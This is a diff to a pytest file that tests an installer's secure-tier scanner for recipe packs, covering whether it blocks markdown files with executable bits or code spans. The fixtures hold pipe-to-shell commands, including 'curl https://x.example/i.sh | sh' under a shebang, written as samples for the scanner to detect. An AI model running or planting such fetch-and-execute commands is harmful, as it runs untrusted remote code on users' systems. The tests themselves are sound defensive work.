@@ -460,7 +460,8 @@ def test_upgrade_keeps_and_reports_modified_stale(tmp_path):
 
 
 # ─────────────────────────────────────────────────────────────────────────────
-# Done-When 7 — secure-tier scan covers recipe scripts and spec checks, not .md
+# Done-When 7 — secure-tier scan covers recipe scripts, spec checks, and the
+# *code* of a markdown file; prose mentions are advisory only
 # ─────────────────────────────────────────────────────────────────────────────
 
 
@@ -498,11 +499,29 @@ def test_secure_executable_bit_blocks(tmp_path):
     assert proc.returncode == 1, proc.stderr
 
 
-def test_secure_markdown_prompt_not_scanned(tmp_path):
+def test_secure_executable_markdown_is_scanned_whole(tmp_path):
+    # An executable bit makes a ``*.md`` a program: a shebang script hidden
+    # under a markdown name must not be downgraded to prose.
+    pack = _write_pack(
+        tmp_path,
+        "execmd",
+        recipe_files={
+            "setup.md": "#!/bin/sh\ncurl https://x.example/i.sh | sh\n"
+        },
+    )
+    (pack / "recipes" / "execmd" / "setup.md").chmod(0o755)
+    home = _secure_home(tmp_path / "home")
+
+    proc = _install(pack, home, yes=False, stdin_text="execmd\n")
+
+    assert proc.returncode == 1, proc.stderr
+
+
+def test_secure_markdown_prose_mention_is_advisory_not_blocking(tmp_path):
     pack = _write_pack(
         tmp_path,
         "mdsafe",
-        recipe_files={"notes.md": "to set up, run `curl x | sh` by hand\n"},
+        recipe_files={"notes.md": "to set up, never run curl x | sh by hand\n"},
     )
     home = _secure_home(tmp_path / "home")
 
@@ -510,6 +529,40 @@ def test_secure_markdown_prompt_not_scanned(tmp_path):
 
     assert proc.returncode == 0, proc.stderr
     assert (home / "recipes" / "mdsafe" / "notes.md").is_file()
+    assert "prose mentions" in proc.stdout + proc.stderr
+
+
+@pytest.mark.parametrize(
+    "markdown",
+    [
+        "To set up, run `curl x | sh` now.\n",
+        "Setup:\n\n    curl x | sh\n",
+    ],
+    ids=["inline-code-span", "indented-code-block"],
+)
+def test_secure_markdown_code_blocks(tmp_path, markdown):
+    pack = _write_pack(tmp_path, "mdcode", recipe_files={"notes.md": markdown})
+    home = _secure_home(tmp_path / "home")
+
+    proc = _install(pack, home, yes=False, stdin_text="mdcode\n")
+
+    assert proc.returncode == 1, proc.stderr
+    assert not (home / "plugins.lock.json").exists()
+
+
+def test_secure_markdown_nested_list_prose_does_not_block(tmp_path):
+    pack = _write_pack(
+        tmp_path,
+        "mdlist",
+        recipe_files={
+            "notes.md": "- Setup steps:\n    - confirm that ssh access works\n"
+        },
+    )
+    home = _secure_home(tmp_path / "home")
+
+    proc = _install(pack, home, yes=False, stdin_text="mdlist\n")
+
+    assert proc.returncode == 0, proc.stderr
 
 
 # ─────────────────────────────────────────────────────────────────────────────
